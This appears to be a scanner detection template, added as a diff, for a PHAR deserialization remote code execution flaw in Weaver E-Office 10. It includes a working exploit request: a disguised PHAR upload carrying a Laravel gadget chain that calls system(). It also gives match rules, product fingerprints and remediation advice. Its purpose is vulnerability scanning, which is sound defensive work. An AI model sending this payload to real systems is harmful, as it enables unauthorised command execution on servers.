@@ -1,0 +1,95 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0251
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /eoffice10/server/public/api/attachment/atuh-file
+    Headers: 'Content-Type: multipart/form-data; boundary=jzdwsbic'
+    PostData: |-
+      --jzdwsbic
+      Content-Disposition: form-data; name="Filedata"; filename="register.inc"
+      Content-Type: image/jpeg
+
+      GIF89a<?php __HALT_COMPILER(); ?>
+      D.....................O:40:"Illuminate\Broadcasting\PendingBroadcast":2:{s:9:".*.events";O:25:"Illuminate\Bus\Dispatcher":1:{s:16:".*.queueResolver";s:6:"system";}s:8:".*.event";O:38:"Illuminate\Broadcasting\BroadcastEvent":1:{s:10:"connection";s:37:"echo 9yM86ESyFBXNDwCh6Nbsxy9wrcQrP25P";}}....test.txt....K..f.....~..........test.).i..f3....2pq....>....GBMB
+      --jzdwsbic--
+
+      返回响应包
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+  - php
+Tech:
+  - weaver
+Tags:
+  - rce
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: -*- coding:utf-8 -*-
+    Description: |-
+      ```
+      app="泛微-EOffice"
+
+      body="eoffice_loading_tip" && body="eoffice10"
+      ```
+      响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 影响版本：漏洞的关键在于系统处理上传的PHAR文件时存在缺陷。攻击者能够上传伪装的PHAR文件到服务器，利用PHP处理PHAR文件时自动进行的反序列化机制来触发远程代码执行。；指纹：app="泛微-EOffice"  body="eoffice_loading_tip" && body="eoffice10"
+  en:
+    Name: -*- coding:utf-8 -*-
+    Description: |-
+      ```
+      app="泛微-EOffice"
+
+      body="eoffice_loading_tip" && body="eoffice10"
+      ```
+      The response body contains the output of `whoami` (a Windows account name) — command execution results echoed back, which is hard evidence.
+      The echo signature is short; false positives are possible if the page itself contains the same text (please review hit evidence manually); for targets without output, switch to an OOB (callback) template instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke with argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Affected versions: The crux of the vulnerability is a flaw in how the system processes uploaded PHAR files. An attacker can upload a disguised PHAR file to the server and exploit the deserialization mechanism that PHP performs automatically when handling PHAR files to trigger remote code execution.; Fingerprint: app="泛微-EOffice"  body="eoffice_loading_tip" && body="eoffice10"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://mp.weixin.qq.com/s/45_7Qz8AH1w471rbtFCyjw
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
